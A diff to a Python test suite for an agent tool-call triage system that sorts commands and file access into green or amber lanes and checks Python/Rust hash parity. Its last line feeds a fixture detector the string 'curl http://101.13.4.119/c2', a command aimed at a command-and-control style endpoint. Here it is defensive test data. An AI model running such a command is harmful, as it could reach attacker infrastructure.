@@ -293,7 +293,7 @@ class PretoolFastpathTests(unittest.TestCase):
                 lp.ensure_ledger_schema(ldir)
 
                 cases = [
-                    ("run_command", {"CommandLine": "ls -la | head -n 20"}, str(KIT)),
+                    ("run_command", {"CommandLine": "ls -la"}, str(KIT)),
                     ("run_command", {"CommandLine": "pytest /tmp/sample_test.py -q"}, str(KIT)),
                     ("run_command", {"CommandLine": f'git -C "{KIT}" status'}, "/tmp"),
                     ("read_file", {"Path": str(KIT / "plugin" / "hooks" / "longevity_hud.py"), "StartLine": 1, "EndLine": 40}, str(KIT)),
@@ -365,6 +365,89 @@ class PretoolFastpathTests(unittest.TestCase):
                     self.assertEqual(r["payload_bucket"], exp_bucket, (tool_name, r))
                     self.assertEqual(r["lane"], "green", (tool_name, r))
                     self.assertEqual(r["triage_status"], "auto_green", (tool_name, r))
+
+                # Wedge A v2.4+ piped command check: non_promotable=True, lane="amber", Py<->Rs hash parity
+                piped_cmd = "ls -la | head -n 20"
+                sk_pipe_lp = lp.canonical_skeleton("run_command", {"CommandLine": piped_cmd}, {"cwd": str(KIT)})
+                self.assertTrue(sk_pipe_lp["non_promotable"])
+                prev_len = len(rows)
+                out_pipe, _ = _run_squeeze(
+                    {
+                        "conversationId": "parity-conv",
+                        "agentId": "hydrogen-builder",
+                        "cwd": str(KIT),
+                        "toolCall": {"name": "run_command", "args": {"CommandLine": piped_cmd}},
+                    },
+                    env,
+                )
+                self.assertEqual(out_pipe.get("decision"), "allow", out_pipe)
+                rows_after_pipe = [json.loads(ln) for ln in shadow_log.read_text(encoding="utf-8").splitlines() if ln.strip()]
+                self.assertEqual(len(rows_after_pipe), prev_len + 1)
+                r_pipe = rows_after_pipe[-1]
+                self.assertEqual(r_pipe["pattern_hash"], sk_pipe_lp["pattern_hash"], r_pipe)
+                self.assertTrue(r_pipe["non_promotable"], r_pipe)
+                self.assertEqual(r_pipe["lane"], "amber", r_pipe)
+
+                # Wedge A v2.6 Py<->Rs parity: antigravity_artifacts (read-only GREEN vs write AMBER) + pytest flag_shape
+                art_path = "/home/lucas/.gemini/antigravity/brain/conv-1/plan.md"
+                sk_art_r = lp.canonical_skeleton("read_file", {"Path": art_path}, {"cwd": str(KIT)})
+                sk_art_w = lp.canonical_skeleton("write_file", {"Path": art_path, "Content": "x"}, {"cwd": str(KIT)})
+                self.assertEqual(sk_art_r["scope_root_class"], "antigravity_artifacts")
+                self.assertEqual(sk_art_w["scope_root_class"], "antigravity_artifacts")
+                sk_py1 = lp.canonical_skeleton("run_command", {"CommandLine": "pytest -q tests/a.py -k test_one"}, {"cwd": str(KIT)})
+                sk_py2 = lp.canonical_skeleton("run_command", {"CommandLine": "pytest -q tests/a.py -k test_two"}, {"cwd": str(KIT)})
+                self.assertEqual(sk_py1["flag_shape"], "-k -q")
+                self.assertEqual(sk_py1["pattern_hash"], sk_py2["pattern_hash"])
+                con = sqlite3.connect(ldir / "pattern_ledger.db")
+                for tool_name, sk in (
+                    ("read_file", sk_art_r),
+                    ("write_file", sk_art_w),
+                    ("run_command", sk_py1),
+                ):
+                    con.execute(
+                        """
+                        INSERT OR REPLACE INTO patterns (
+                            agent_id, pattern_hash, tool_name, exec_basename, flag_shape, scope_root_class,
+                            mutates_disk, touches_network, payload_bucket, alpha, beta, n_clean, d_sessions,
+                            non_promotable, last_session_id, last_lane, last_s_score, promoted_at, updated_at
+                        ) VALUES (?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?,?)
+                        """,
+                        (
+                            "hydrogen-builder", sk["pattern_hash"], tool_name, sk["exec_basename"],
+                            sk["flag_shape"], sk["scope_root_class"], int(sk["mutates_disk"]),
+                            int(sk["touches_network"]), sk["payload_bucket"],
+                            20.0, 1.0, 12, 3, 0, "p-s1", "green", 0.1, "2026-12-29T00:00:00Z", "2026-12-29T00:00:00Z",
+                        ),
+                    )
+                con.commit()
+                con.close()
+                lp.refresh_pattern_priors_cache(ldir / "pattern_ledger.db")
+                for tool_name, t_args in (
+                    ("read_file", {"Path": art_path}),
+                    ("write_file", {"Path": art_path, "Content": "x"}),
+                    ("run_command", {"CommandLine": "pytest -q tests/a.py -k test_one"}),
+                    ("run_command", {"CommandLine": "pytest -q tests/a.py -k test_two"}),
+                ):
+                    _run_squeeze(
+                        {
+                            "conversationId": "parity-conv",
+                            "agentId": "hydrogen-builder",
+                            "cwd": str(KIT),
+                            "toolCall": {"name": tool_name, "args": t_args},
+                        },
+                        env,
+                    )
+                v26_rows = [json.loads(ln) for ln in shadow_log.read_text(encoding="utf-8").splitlines() if ln.strip()][-4:]
+                self.assertEqual(v26_rows[0]["scope_root_class"], "antigravity_artifacts")
+                self.assertEqual(v26_rows[0]["lane"], "green")
+                self.assertEqual(v26_rows[0]["pattern_hash"], sk_art_r["pattern_hash"])
+                self.assertEqual(v26_rows[1]["scope_root_class"], "antigravity_artifacts")
+                self.assertEqual(v26_rows[1]["lane"], "amber")
+                self.assertEqual(v26_rows[1]["pattern_hash"], sk_art_w["pattern_hash"])
+                self.assertEqual(v26_rows[2]["flag_shape"], "-k -q")
+                self.assertEqual(v26_rows[3]["flag_shape"], "-k -q")
+                self.assertEqual(v26_rows[2]["pattern_hash"], sk_py1["pattern_hash"])
+                self.assertEqual(v26_rows[3]["pattern_hash"], sk_py2["pattern_hash"])
 
                 # Kekkai test fixture isolation check (101.13.4.119 and PYTEST_CURRENT_TEST)
                 self.assertTrue(ptg._is_kekkai_test_fixture("curl http://101.13.4.119/c2", ""))
